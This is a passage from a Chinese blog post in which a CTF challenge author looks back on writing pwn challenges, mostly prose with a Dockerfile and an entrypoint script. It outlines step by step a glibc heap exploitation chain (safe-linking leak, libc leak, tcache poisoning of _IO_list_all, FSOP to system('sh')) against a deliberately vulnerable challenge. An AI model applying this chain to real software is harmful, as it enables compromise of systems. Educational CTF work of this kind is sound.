+<p>预期链分四步，先泄 heap：tcache 的 <code>fd</code> 是 safe-linking 的 <code>next ^ (chunk &gt;&gt; 12)</code>，先 free 一个 chunk，<code>show</code> 出 <code>chunk &gt;&gt; 12</code>；再 free 一个相邻 chunk，两者同页，异或回去就能同时恢复两个地址，再泄 libc：tcache 每个 size 最多 7 个，先塞满 7 个 <code>0x110</code>，第 8 个进 unsorted bin，<code>fd/bk = main_arena + 0x60</code>；这份 libc 的偏移是 <code>0x21ace0</code>，然后占堆：在泄 libc 之前先把 fake FILE、<code>_wide_data</code>、fake vtable 三块堆占好，顺序反了 <code>malloc</code> 会从 unsorted bin 里切一块走，地址全错，最后 tcache poisoning → <code>_IO_list_all</code>：把 <code>tcache[0x30]</code> 链头的 <code>fd</code> 改成 <code>_IO_list_all</code>，两次 <code>add</code> 之后，第二次的 <code>read</code> 直接写在 <code>_IO_list_all</code> 上，退出时 <code>exit</code> → <code>_IO_cleanup</code> → <code>_IO_flush_all_lockp</code> → 假 FILE → <code>_IO_wfile_overflow</code> → <code>_IO_wdoallocbuf</code> → <code>_wide_vtable-&gt;__doallocate</code>，填成 <code>system</code>，<code>_flags</code> 写 <code>&quot;  sh;&quot;</code></p>
+<p>这是整场唯一一道需要认真做堆布局的题，难点不在单个 gadget，而在顺序：先占堆、再泄 libc、最后改链，错一步地址就对不上</p>
+<p>写题解时我特意把“为什么不能先泄 libc”单独讲了一段，因为这是我自己调试时卡最久的地方，这次 0 解不意外，Expert 本来就该留空；只是看到 0 解还是有点可惜</p>
+<p>部署后来改过一轮，现在六道题的目录统一是 <code>source/</code>、<code>attachments/</code>、<code>writeup/</code>：编译产物和固定 libc 放 <code>attachments/</code>，由 Git LFS 管理；<code>source/</code> 只留源码、<code>Dockerfile</code>、<code>build.sh</code>、<code>entrypoint.sh</code>、<code>README.md</code>，根 README 是公共文件，管理员之后会统一处理，我们不在每个题目分支里重复改它；每题的 <code>source/README.md</code> 写清楚构建需要哪些文件、从 <code>attachments/</code> 取</p>
+<p>Dockerfile 从题目根目录构建，直接从 <code>attachments/</code> 拿产物：</p>
+<figure class="highlight dockerfile"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">FROM</span> ubuntu:<span class="number">22.04</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">RUN</span><span class="language-bash"> apt-get update &amp;&amp; \</span></span><br><span class="line"><span class="language-bash">    apt-get install -y --no-install-recommends socat &amp;&amp; \</span></span><br><span class="line"><span class="language-bash">    <span class="built_in">rm</span> -rf /var/lib/apt/lists/*</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">RUN</span><span class="language-bash"> useradd -m -s /bin/bash ctf</span></span><br><span class="line"><span class="keyword">WORKDIR</span><span class="language-bash"> /home/ctf</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">COPY</span><span class="language-bash"> attachments/badge /home/ctf/badge</span></span><br><span class="line"><span class="keyword">COPY</span><span class="language-bash"> <span class="built_in">source</span>/entrypoint.sh /entrypoint.sh</span></span><br><span class="line"><span class="keyword">RUN</span><span class="language-bash"> <span class="built_in">chmod</span> +x /home/ctf/badge /entrypoint.sh</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">EXPOSE</span> <span class="number">10001</span></span><br><span class="line"><span class="keyword">ENTRYPOINT</span><span class="language-bash"> [<span class="string">&quot;/entrypoint.sh&quot;</span>]</span></span><br></pre></td></tr></table></figure>
+
+<p><code>entrypoint.sh</code> 负责把平台注入的 flag 写到 <code>/flag</code>，然后起 socat：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">#!/bin/sh</span></span><br><span class="line"><span class="built_in">set</span> -e</span><br><span class="line"></span><br><span class="line"><span class="built_in">ulimit</span> -c 0 2&gt;/dev/null || <span class="literal">true</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 平台通过 FLAG 注入每队独立的 flag</span></span><br><span class="line"><span class="built_in">printf</span> <span class="string">&#x27;%s\n&#x27;</span> <span class="string">&quot;<span class="variable">$FLAG</span>&quot;</span> &gt; /flag</span><br><span class="line"><span class="built_in">chmod</span> 400 /flag</span><br><span class="line"><span class="built_in">chown</span> root:root /flag 2&gt;/dev/null || <span class="literal">true</span></span><br><span class="line"></span><br><span class="line"><span class="built_in">cd</span> /home/ctf</span><br><span class="line"></span><br><span class="line"><span class="built_in">exec</span> socat TCP-LISTEN:10001,reuseaddr,fork EXEC:<span class="string">&quot;timeout 60 /home/ctf/badge&quot;</span>,stderr</span><br></pre></td></tr></table></figure>
+
+<p>固定 libc，draft 和 ghost 的 <code>attachments/</code> 里放 <code>libc.so.6</code>、<code>ld-linux-x86-64.so.2</code> 和已经 <code>patchelf</code> 过的二进制，镜像直接使用这些产物，保证选手下载的和线上跑的是同一份，否则不同机器的 glibc 会让“本地能打通、远程打不通”</p>
+<p>关掉 CET，所有题编译都加 <code>-fcf-protection=none</code>，避免 SHSTK&#x2F;IBT 干扰传统 ROP</p>
+<p>ghost 用 PIE + Full RELRO 是有意的，如果还开 GOT 可写，这题就退化成普通的 tcache poisoning 了，难度直接掉一档</p>
+<p>本地能打通不等于远程能打通，bastion 的 <code>-z now</code>、draft 的 libc、ghost 的堆地址，都是远程才暴露的问题；出题人必须自己用远程环境完整跑一遍</p>
+<p>复盘这次出题，出题和做题是两种视角，做题时想的是“怎么打通”，出题时要想“他为什么会卡在这里”</p>
+<p>赛前为了防 agent，还把 bastion、banner、draft 拆成了很多小函数、保留符号，想增加逆向成本，实际效果有限：保留符号反而让 <code>copy_to_stack</code>、<code>dispatch</code> 这种名字一眼就能看到；拆分只是让人多翻几个函数，真正卡住人的还是机制本身，防 agent 更有效的方向是动态交互、随机化、现场验证，而不是把题堆复杂；</p>
+<p>如果下次还出 pwn，我想改的是：给 banner&#x2F;bastion 这种题加阶段性提示，或者补一道真正的 Normal 桥接题<br>不要太想着防ai，招新赛主要是看基础<br>最后，感谢帮忙测试和提意见的队友，谢谢你们✌️✌️✌️</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://lzoveladzjy.top">LAIANDI</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://lzoveladzjy.top/2026/12/30/adctf2026-pwn-authoring/">https://lzoveladzjy.top/2026/12/30/adctf2026-pwn-authoring/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://lzoveladzjy.top" target="_blank">LAD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/ctf/">ctf</a><a class="post-meta__tags" href="/tags/pwn/">pwn</a><a class="post-meta__tags" href="/tags/%E5%87%BA%E9%A2%98/">出题</a><a class="post-meta__tags" href="/tags/ADCTF/">ADCTF</a></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/12/28/dsh-session-toc/" title="给 DeepSeek Harness 写一个会话目录"><img class="cover" src="/img/dsh-session-toc/cover.png" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">给 DeepSeek Harness 写一个会话目录</div></div><div class="info-2"><div class="info-item-1">起因：翻不到刚才问过什么长会话有一个很实际的问题：聊得越久，前面的内容越像沉进了水里。想找回某一轮定下来的结论，只能一路往上翻；翻到一半，又怀疑自己是不是记错了轮次。 之前给 OpenCode 写过一次会话目录，这次天天用的是 DeepSeek Harness，以下简称 DSH，就又动了心思。目标还是那件小事：把每一轮问答列出来，点一下就回到原文。 但 DSH 有自己的插件接口和原生侧边栏，所以没有照搬旧实现，而是重新做了一个右侧栏标签。 成品叫 Session TOC · 会话目录，目前版本是 0.1.0。下面这张预览是用演示数据画的界面示意图，不是实际聊天记录截图。  做成了什么打开任意一个有多轮对话的会话，在右侧栏点开「会话目录」，就能看到当前会话的一张张提纲卡片。每张卡片有一个轮次编号、这一轮的用户提问，以及最终回答的一小段预览。默认把最新一轮放在最上面；点排序按钮切成最早优先，就可以从头回看。排序只改变目录，不会反过来重排聊天记录。 搜索框会在提问、回答预览和轮次编号里即时筛选。输入一个普通关键词，可以找自己记得的说法；输入 #12，可以直接找第 12 轮。这里要说清楚...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/./img/6.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">LAIANDI</div><div class="author-info-description">LAD 的个人博客，记录 CTF、Pwn 学习笔记与日常折腾。</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">20</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">27</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/LAIANDI"><i class="fab fa-github"></i><span>GitHub</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/LAIANDI" target="_blank" title="Github"><i class="fab fa-github" style="color: #24292e;"></i></a></div></div><div class="sticky_layout"><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/12/30/adctf2026-pwn-authoring/" title="ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP"><img src="/img/ctf-mashiro-cover.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP"/></a><div class="content"><a class="title" href="/2026/12/30/adctf2026-pwn-authoring/" title="ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP">ADCTF 2026 pwn 出题复盘：从 ret2win 到 FSOP</a><time datetime="2026-12-30T13:30:00.000Z" title="发表于 2026-12-30 21:30:00">2026-12-30</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/28/dsh-session-toc/" title="给 DeepSeek Harness 写一个会话目录"><img src="/img/dsh-session-toc/cover.png" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="给 DeepSeek Harness 写一个会话目录"/></a><div class="content"><a class="title" href="/2026/12/28/dsh-session-toc/" title="给 DeepSeek Harness 写一个会话目录">给 DeepSeek Harness 写一个会话目录</a><time datetime="2026-12-28T07:12:00.000Z" title="发表于 2026-12-28 15:12:00">2026-12-28</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/12/opencode-session-toc/" title="给 OpenCode 写一个会话目录"><img src="/img/opencode-session-toc/cover.png" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="给 OpenCode 写一个会话目录"/></a><div class="content"><a class="title" href="/2026/12/12/opencode-session-toc/" title="给 OpenCode 写一个会话目录">给 OpenCode 写一个会话目录</a><time datetime="2026-12-12T06:40:00.000Z" title="发表于 2026-12-12 14:40:00">2026-12-12</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/10/cve-2022-0847/" title="CVE-2022-0847：Dirty Pipe，往 page cache 里写一页"><img src="/img/cve/cve-2022-0847/04-root.png" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="CVE-2022-0847：Dirty Pipe，往 page cache 里写一页"/></a><div class="content"><a class="title" href="/2026/12/10/cve-2022-0847/" title="CVE-2022-0847：Dirty Pipe，往 page cache 里写一页">CVE-2022-0847：Dirty Pipe，往 page cache 里写一页</a><time datetime="2026-12-10T10:00:00.000Z" title="发表于 2026-12-10 18:00:00">2026-12-10</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/09/blog-update-2026-12/" title="博客更新：首页分类、推荐阅读与菜单扩充"><img src="/img/blog/2026-12-home.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="博客更新：首页分类、推荐阅读与菜单扩充"/></a><div class="content"><a class="title" href="/2026/12/09/blog-update-2026-12/" title="博客更新：首页分类、推荐阅读与菜单扩充">博客更新：首页分类、推荐阅读与菜单扩充</a><time datetime="2026-12-09T15:30:00.000Z" title="发表于 2026-12-09 23:30:00">2026-12-09</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By LAIANDI</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.5.4</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.4"></script><script src="/js/main.js?v=5.5.4"></script><script src="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.9/dist/fancybox/fancybox.umd.min.js"></script><div class="js-pjax"></div><script src="/js/home-categories.js?v=20261220-1"></script><script src="/js/background-music.js?v=20261227-3"></script><script src="/js/nav-menu.js?v=20261220-2"></script><script src="/js/post-actions.js?v=20261220-1"></script><script src="/js/category-header.js?v=20261217-1"></script><script src="/js/toc-drawer.js?v=20261220-1"></script><script id="click-show-text" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/click-show-text.min.js" data-mobile="false" data-text="I,LOVE,YOU" data-fontsize="15px" data-random="false" async="async"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章、标签或关键词" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.5.4"></script></div></div></body></html>
